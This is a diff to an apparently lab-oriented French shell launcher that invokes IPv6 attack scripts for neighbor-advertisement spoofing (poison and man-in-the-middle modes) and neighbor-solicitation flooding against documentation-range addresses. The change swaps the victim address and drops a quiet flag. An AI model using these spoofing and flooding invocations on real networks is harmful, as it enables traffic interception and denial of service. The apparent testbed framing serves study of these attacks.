@@ -36,20 +36,20 @@ OPT_DRY=""
 case "$choix" in
     1)
         python3 "$DIR/na_spoof.py" --iface "$iface" --phase "$phase" --essai "$essai" \
-            --routeur-ip 2001:db8:10:10::1 --victime-ip 2001:db8:10:10::10 \
-            --mode poison --duree "$duree" --silencieux $OPT_DRY
+            --routeur-ip 2001:db8:10:10::1 --victime-ip 2001:db8:10:10::1002 \
+            --mode poison --duree "$duree"  $OPT_DRY
         ;;
     2)
         read -p "MAC réelle du routeur [02:42:ac:11:00:02] : " rmac
         rmac=${rmac:-02:42:ac:11:00:02}
         python3 "$DIR/na_spoof.py" --iface "$iface" --phase "$phase" --essai "$essai" \
-            --routeur-ip 2001:db8:10:10::1 --victime-ip 2001:db8:10:10::10 \
-            --mode mitm --routeur-mac "$rmac" --duree "$duree" --silencieux $OPT_DRY
+            --routeur-ip 2001:db8:10:10::1 --victime-ip 2001:db8:10:10::1002 \
+            --mode mitm --routeur-mac "$rmac" --duree "$duree"  $OPT_DRY
         ;;
     3)
         python3 "$DIR/ns_flood.py" --iface "$iface" --phase "$phase" --essai "$essai" \
             --prefixe 2001:db8:10:10::/64 --nb-adresses 2000 --debit 200 \
-            --duree "$duree" --ping-cible 2001:db8:10:10::1 --silencieux $OPT_DRY
+            --duree "$duree" --ping-cible 2001:db8:10:10::1  $OPT_DRY
         ;;
     4)
         read -p "Mode (mitm/dos) [mitm] : " mode_ra
